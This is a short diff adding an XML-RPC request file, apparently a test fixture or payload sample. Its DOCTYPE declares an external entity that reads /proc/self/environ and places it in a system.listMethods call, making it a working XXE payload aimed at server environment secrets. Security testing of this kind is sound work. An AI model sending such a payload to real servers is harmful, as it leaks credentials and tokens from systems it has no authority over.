@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE methodCall [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]>
+<methodCall>
+  <methodName>system.listMethods</methodName>
+  <params><param><value><string>&xxe;</string></value></param></params>
+</methodCall>
